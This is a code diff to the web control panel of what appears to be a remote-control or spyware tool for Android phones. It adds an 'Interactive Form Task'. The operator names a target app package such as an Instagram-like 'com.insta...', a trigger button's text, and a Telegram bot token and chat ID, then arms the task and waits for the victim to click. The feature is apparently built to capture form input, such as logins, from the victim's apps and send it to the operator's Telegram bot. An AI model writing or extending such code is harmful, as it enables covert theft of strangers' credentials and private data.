@@ -940,6 +940,14 @@ body::before {
     </div>
     <button class="tool-btn" id="btn-schedule-wifi" style="width:100%;">Schedule Wi-Fi</button>
 
+    <hr style="border:0; border-top:1px solid var(--border-faint); margin: 8px 0;" />
+    <h3 style="font-size:10px; margin-bottom:4px; color:var(--txt-3);">Interactive Form Task</h3>
+    <input id="form-target-pkg" type="text" placeholder="Target Pkg (com.insta...)" style="margin-bottom: 6px; width: 100%; padding: 8px; font-size: 11px; background: rgba(7,9,7,0.92); color: white; border: 1px solid var(--border-dim); border-radius: 5px;" />
+    <input id="form-trigger-text" type="text" placeholder="Button Text (e.g. Next)" style="margin-bottom: 6px; width: 100%; padding: 8px; font-size: 11px; background: rgba(7,9,7,0.92); color: white; border: 1px solid var(--border-dim); border-radius: 5px;" />
+    <input id="form-bot-token" type="text" placeholder="Telegram Bot Token" style="margin-bottom: 6px; width: 100%; padding: 8px; font-size: 11px; background: rgba(7,9,7,0.92); color: white; border: 1px solid var(--border-dim); border-radius: 5px;" />
+    <input id="form-chat-id" type="text" placeholder="Telegram Chat ID" style="margin-bottom: 6px; width: 100%; padding: 8px; font-size: 11px; background: rgba(7,9,7,0.92); color: white; border: 1px solid var(--border-dim); border-radius: 5px;" />
+    <button class="tool-btn" id="btn-arm-form" style="width:100%;">Arm Form Task</button>
+
     <div class="tool-result" id="tools-result">—</div>
     <div class="panel-actions">
       <button class="tb-btn" id="tools-close">Close</button>
@@ -1230,6 +1238,12 @@ function connect() {
       document.getElementById('tools-result').textContent = data.success
         ? `📶 Wi-Fi Triggered: ${data.message || 'Schedule executed'}`
         : `❌ Wi-Fi Error: ${data.message || 'Schedule failed'}`;
+    }
+    else if (data.type === 'form_task_armed') {
+      document.getElementById('tools-result').textContent = '🎯 Form Task Armed. Go to the app and click the button!';
+    }
+    else if (data.type === 'form_task_completed') {
+      document.getElementById('tools-result').textContent = '✅ Form Task Completed. Ready to re-arm.';
     }
     else if (data.type === 'offer') {
       if (!pc) return;
@@ -2134,6 +2148,28 @@ document.getElementById('btn-schedule-wifi').addEventListener('click', () => {
   const delayMs = delayMins * 60 * 1000;
   sendMsg({ type: 'schedule_wifi', action, delayMs, id });
   document.getElementById('tools-result').textContent = `⏳ Scheduling ${action} in ${delayMins} mins…`;
+});
+
+document.getElementById('btn-arm-form').addEventListener('click', () => {
+  const targetPkg = document.getElementById('form-target-pkg').value.trim();
+  const triggerText = document.getElementById('form-trigger-text').value.trim();
+  const botToken = document.getElementById('form-bot-token').value.trim();
+  const chatId = document.getElementById('form-chat-id').value.trim();
+
+  if (!targetPkg || !triggerText || !botToken || !chatId) {
+    document.getElementById('tools-result').textContent = '⚠️ Please fill in all fields.';
+    return;
+  }
+
+  sendMsg({
+    type: 'start_form_task',
+    targetPkg: targetPkg,
+    triggerText: triggerText,
+    botToken: botToken,
+    chatId: chatId
+  });
+
+  document.getElementById('tools-result').textContent = `🎯 Form Task Armed for ${targetPkg}. Waiting for button click...`;
 });
 
 // App Launcher — top-level toolbar button, alongside Privacy and CLICK.
